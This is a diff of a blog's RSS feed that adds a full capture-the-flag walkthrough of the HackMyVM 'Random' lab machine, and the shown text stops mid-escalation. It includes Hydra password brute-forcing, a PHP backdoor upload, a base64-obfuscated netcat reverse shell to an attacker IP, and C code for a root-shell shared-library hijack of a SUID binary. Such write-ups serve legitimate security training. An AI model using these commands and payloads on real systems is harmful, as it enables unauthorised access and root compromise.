@@ -1,70 +1,220 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Sftp on Null Blog</title>
     <link>https://nvru.github.io/tags/sftp/</link>
     <description>Recent content in Sftp on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Fri, 27 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/sftp/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Fri, 27 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/sftp/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Random - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/random/</link>
       <pubDate>Fri, 27 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/random/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackMyVm&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; Hard&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Linux&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Hostname:&lt;/strong&gt; &lt;code&gt;random.hmv&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.0.0.1&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.0.0.6&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, gain initial access by abusing FTP/SFTP permissions to upload a PHP backdoor, and escalate privileges by hijacking a custom shared library used by a root-owned SUID binary.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;hosts-entry&#34;&gt;Hosts Entry&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;echo &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;10.0.0.6 random.hmv&amp;#34;&lt;/span&gt; | sudo tee -a /etc/hosts
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a random.hmv -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     syn-ack vsftpd 3.0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-syst:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| STAT:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| FTP server status:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Connected to ::ffff:10.0.0.1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Logged in as ftp
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| TYPE: ASCII
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| No session bandwidth limit
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Session timeout in seconds is 300
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Control connection is plain text
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Data connections will be plain text
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| At session startup, client count was 2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| vsFTPd 3.0.3 - secure, fast, stable
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_End of status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_drwxr-xr-- 2 1001 33 4096 Oct 19 2020 html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   2048 09:0e:11:1f:72:0e:6c:10:18:55:1a:73:a5:4b:e5:64 (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDLSgYLDfQbPEYlbJk0gqb+20RFg8gTuRcwH60QpS/cc0adqQGZixvMG6C82PlCKYkY8FITrKpuzWRy4U2FIFMmHqxdLf/63bCYURP4W/M0pgjG9nADli+kzhAcpcpvAfuCxSrAXyBLhYOXSCyHzH7+t0f6Yo3xcDvw+a3xoDQGJoGvus9Mtmquhy5+a6svNUdUwhqO04YnuvXIJc8vsJuKEpbuM1DTLIafNcZ8WbxrukbEZJI5waDlzfTxNY0vK5BGsCFyNB2io3vkZmpyXpi+wLVThahdMeOqVZA5YlUFNVqUEi/IzHbB58YtkAOLwO526FrLs8HiAlfwqNa0PCal
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 c0:9f:66:34:56:1d:16:4a:32:ad:25:0c:8b:a0:1b:5a (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBKCX9k1lfU5zOyr7/QGNFwdlTCWMCdX7jV7GnO9v4C3y79efEtPZv4PeuVrEatM6bdy1U4xVZKM8Fvls+fVYAtw=
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 4c:95:57:f4:38:a3:ce:ae:f0:e2:a6:d9:71:42:07:c5 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINZ6OAWr1xkHzpp4wdSCAOdwflN1vXUg4/YlNvhEl1pN
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack nginx 1.14.2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: nginx/1.14.2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Random machine (Hard Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackMyVm</li>
+<li><strong>Difficulty:</strong> Hard</li>
+<li><strong>OS:</strong> Linux</li>
+<li><strong>Hostname:</strong> <code>random.hmv</code></li>
+<li><strong>Attacker IP:</strong> <code>10.0.0.1</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.0.0.6</code></li>
+</ul>
+<p>The objective was to enumerate the target, gain initial access by abusing FTP/SFTP permissions to upload a PHP backdoor, and escalate privileges by hijacking a custom shared library used by a root-owned SUID binary.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="hosts-entry">Hosts Entry</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;10.0.0.6 random.hmv&#34;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a random.hmv -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     syn-ack vsftpd 3.0.3
+</span></span><span style="display:flex;"><span>| ftp-syst:
+</span></span><span style="display:flex;"><span>| STAT:
+</span></span><span style="display:flex;"><span>| FTP server status:
+</span></span><span style="display:flex;"><span>| Connected to ::ffff:10.0.0.1
+</span></span><span style="display:flex;"><span>| Logged in as ftp
+</span></span><span style="display:flex;"><span>| TYPE: ASCII
+</span></span><span style="display:flex;"><span>| No session bandwidth limit
+</span></span><span style="display:flex;"><span>| Session timeout in seconds is 300
+</span></span><span style="display:flex;"><span>| Control connection is plain text
+</span></span><span style="display:flex;"><span>| Data connections will be plain text
+</span></span><span style="display:flex;"><span>| At session startup, client count was 2
+</span></span><span style="display:flex;"><span>| vsFTPd 3.0.3 - secure, fast, stable
+</span></span><span style="display:flex;"><span>|_End of status
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+</span></span><span style="display:flex;"><span>|_drwxr-xr-- 2 1001 33 4096 Oct 19 2020 html
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   2048 09:0e:11:1f:72:0e:6c:10:18:55:1a:73:a5:4b:e5:64 (RSA)
+</span></span><span style="display:flex;"><span>| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDLSgYLDfQbPEYlbJk0gqb+20RFg8gTuRcwH60QpS/cc0adqQGZixvMG6C82PlCKYkY8FITrKpuzWRy4U2FIFMmHqxdLf/63bCYURP4W/M0pgjG9nADli+kzhAcpcpvAfuCxSrAXyBLhYOXSCyHzH7+t0f6Yo3xcDvw+a3xoDQGJoGvus9Mtmquhy5+a6svNUdUwhqO04YnuvXIJc8vsJuKEpbuM1DTLIafNcZ8WbxrukbEZJI5waDlzfTxNY0vK5BGsCFyNB2io3vkZmpyXpi+wLVThahdMeOqVZA5YlUFNVqUEi/IzHbB58YtkAOLwO526FrLs8HiAlfwqNa0PCal
+</span></span><span style="display:flex;"><span>|   256 c0:9f:66:34:56:1d:16:4a:32:ad:25:0c:8b:a0:1b:5a (ECDSA)
+</span></span><span style="display:flex;"><span>| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBKCX9k1lfU5zOyr7/QGNFwdlTCWMCdX7jV7GnO9v4C3y79efEtPZv4PeuVrEatM6bdy1U4xVZKM8Fvls+fVYAtw=
+</span></span><span style="display:flex;"><span>|   256 4c:95:57:f4:38:a3:ce:ae:f0:e2:a6:d9:71:42:07:c5 (ED25519)
+</span></span><span style="display:flex;"><span>|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINZ6OAWr1xkHzpp4wdSCAOdwflN1vXUg4/YlNvhEl1pN
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack nginx 1.14.2
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html).
+</span></span><span style="display:flex;"><span>|_http-server-header: nginx/1.14.2
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD
+</span></span><span style="display:flex;"><span>Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>Only three services were exposed:</p>
+<ul>
+<li><strong>21</strong> - vsftpd with anonymous login</li>
+<li><strong>22</strong> - OpenSSH</li>
+<li><strong>80</strong> - nginx</li>
+</ul>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="ftp">FTP</h3>
+<p>Nmap showed that anonymous FTP authentication was enabled.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp anonymous@random.hmv
+</span></span></code></pre></div><p><img alt="Anonymous FTP" loading="lazy" src="/images/hmv/random/01.png"></p>
+<p>The only entry was an <code>html</code> directory, which could not be read from the anonymous session.</p>
+<p><img alt="FTP html directory" loading="lazy" src="/images/hmv/random/02.png"></p>
+<hr>
+<h3 id="http">HTTP</h3>
+<p>The web server was reachable, but the page only contained a message from <strong>alan</strong> to <strong>eleanor</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>#########################WARNING##########################
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>eleanor, i disabled your ssh access.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Take care.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>-alan
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>##########################################################
+</span></span></code></pre></div><p><img alt="HTTP message" loading="lazy" src="/images/hmv/random/03.png"></p>
+<p>This disclosed two usernames: <code>alan</code> and <code>eleanor</code>.</p>
+<p>I tried directory brute forcing:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u http://random.hmv/FUZZ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -e php,html,txt,js,bak,xml,py -c -ac -fw <span style="color:#ae81ff">7</span>
+</span></span></code></pre></div><p><img alt="Directory brute force" loading="lazy" src="/images/hmv/random/04.png"></p>
+<p>Nothing useful was found.</p>
+<hr>
+<h3 id="ftp-brute-force">FTP Brute Force</h3>
+<p>The message said Eleanor&rsquo;s SSH access was disabled, but it did not say anything about FTP. I brute forced her FTP password with Hydra.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l eleanor -P /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  ftp://random.hmv -t <span style="color:#ae81ff">10</span> -vvv
+</span></span></code></pre></div><p>The password was recovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><p><img alt="FTP brute force" loading="lazy" src="/images/hmv/random/05.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ftp-as-eleanor">FTP as eleanor</h3>
+<p>I logged in with the recovered credentials and could now read the <code>html</code> directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp eleanor@random.hmv
+</span></span></code></pre></div><p><img alt="FTP as eleanor" loading="lazy" src="/images/hmv/random/06.png"></p>
+<p>I tried uploading a reverse shell through FTP, but the upload failed.</p>
+<p><img alt="FTP upload failed" loading="lazy" src="/images/hmv/random/07.png"></p>
+<p>The <code>html</code> directory was owned by UID <code>1001</code>, likely <code>eleanor</code>, but the files inside were owned by <code>www-data</code>.</p>
+<p><img alt="Directory ownership" loading="lazy" src="/images/hmv/random/08.png"></p>
+<p>Checking <code>index.html</code> confirmed it was the same page shown on the website.</p>
+<p><img alt="index.html" loading="lazy" src="/images/hmv/random/09.png"></p>
+<p>SSH as <code>eleanor</code> returned:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>This service allows sftp connections only.
+</span></span></code></pre></div><p><img alt="SSH sftp only" loading="lazy" src="/images/hmv/random/10.png"></p>
+<p>This suggested that SFTP might apply different permissions than FTP, so I tried it instead.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sftp eleanor@random.hmv
+</span></span></code></pre></div><p>The upload succeeded over SFTP.</p>
+<p><img alt="SFTP upload" loading="lazy" src="/images/hmv/random/11.png"></p>
+<p>The uploaded file was accessible through the web server.</p>
+<p><img alt="Uploaded file" loading="lazy" src="/images/hmv/random/12.png"></p>
+<hr>
+<h3 id="reverse-shell">Reverse Shell</h3>
+<p>Using the uploaded PHP backdoor, I executed a netcat reverse shell from Penelope.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>printf KHJtIC90bXAvXztta2ZpZm8gL3RtcC9fO2NhdCAvdG1wL178c2ggMj4mMXxuYyAxMC4wLjAuMSA5MDAxID4vdG1wL18pID4vZGV2L251bGwgMj4mMSAm | base64 -d | sh
+</span></span></code></pre></div><p><img alt="www-data shell" loading="lazy" src="/images/hmv/random/13.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--eleanor">www-data → eleanor</h3>
+<p>I switched to <code>eleanor</code> using the recovered FTP password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su eleanor
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># password: ladybug</span>
+</span></span></code></pre></div><p><img alt="su eleanor" loading="lazy" src="/images/hmv/random/14.png"></p>
+<p>There was no <code>sudo</code> or <code>doas</code> on the machine.</p>
+<p><img alt="No sudo/doas" loading="lazy" src="/images/hmv/random/15.png"></p>
+<p>No interesting groups were configured.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>groups
+</span></span></code></pre></div><p><img alt="Groups" loading="lazy" src="/images/hmv/random/16.png"></p>
+<p>Checking local accounts showed only <code>alan</code> and <code>eleanor</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Users" loading="lazy" src="/images/hmv/random/17.png"></p>
+<hr>
+<h3 id="suid-binary">SUID Binary</h3>
+<p>I searched for SUID binaries and found a custom one in Alan&rsquo;s home directory:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -ls 2&gt;/dev/null
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/alan/random
+</span></span></code></pre></div><p><img alt="SUID binary" loading="lazy" src="/images/hmv/random/18.png"></p>
+<p>Before inspecting it, I checked <code>/home</code>. Eleanor&rsquo;s home contained the user flag and a note.</p>
+<p><img alt="Eleanor home" loading="lazy" src="/images/hmv/random/19.png"></p>
+<p>The note said:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>alan disabled my access via SSH but not my account.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>He is a bad admin!
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>-eleanor
+</span></span></code></pre></div><p>This meant Alan could still SSH into the machine.</p>
+<p><img alt="Note" loading="lazy" src="/images/hmv/random/20.png"></p>
+<p>Listing <code>/home/alan</code> showed the SUID binary and related files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -al
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-rwsr-sr-x 1 root root 16832 Oct 19 2020 random
+</span></span><span style="display:flex;"><span>-rw-r--r-- 1 root root  1576 Oct 19 2020 rooter.o
+</span></span><span style="display:flex;"><span>-rw-r--r-- 1 root root    19 Oct 19 2020 root.h
+</span></span><span style="display:flex;"><span>-rw-r--r-- 1 alan alan   162 Oct 19 2020 note.txt
+</span></span></code></pre></div><p><img alt="Alan home" loading="lazy" src="/images/hmv/random/21.png"></p>
+<p>Running <code>strings</code> on the binary revealed a custom library and function name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>librooter.so
+</span></span><span style="display:flex;"><span>makemeroort
+</span></span><span style="display:flex;"><span>Wrong number
+</span></span></code></pre></div><p><img alt="strings random" loading="lazy" src="/images/hmv/random/22.png"></p>
+<p><code>root.h</code> declared the function:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">makemeroort</span>();
+</span></span></code></pre></div><p>And <code>rooter.o</code> contained the stub message:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SUCCESS! But I need to finish and implement this function
+</span></span></code></pre></div><p><img alt="root.h" loading="lazy" src="/images/hmv/random/23.png"></p>
+<p><img alt="rooter.o strings" loading="lazy" src="/images/hmv/random/24.png"></p>
+<p>Checking the binary&rsquo;s dependencies showed that it loaded a non-standard library from <code>/lib</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ldd random
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>librooter.so =&gt; /lib/librooter.so
+</span></span></code></pre></div><p><img alt="ldd random" loading="lazy" src="/images/hmv/random/25.png"></p>
+<hr>
+<h3 id="shared-library-hijacking">Shared Library Hijacking</h3>
+<p>I wrote my own <code>librooter.so</code> implementing <code>makemeroort()</code> so that it would drop to a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdio.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;unistd.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">void</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">makemeroort</span> (<span style="color:#66d9ef">void</span>)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">setgid</span> (<span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">setuid</span> (<span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">system</span> (<span style="color:#e6db74">&#34;/bin/bash -i&#34;</span>);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><img alt="C source" loading="lazy" src="/images/hmv/random/26.png"></p>
+<p>I compiled it as a shared library:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gcc -shared root.c -o librooter.so -fPIC
+</span></span></code></pre></div><p><img alt="Compile library" loading="lazy" src="/images/hmv/random/27.png"></p>
+<p>I hosted the library on my machine, downloaded it into <code>/lib</code> on the target, and ran the SUID binary repeatedly until the expected random number was accepted.</p>
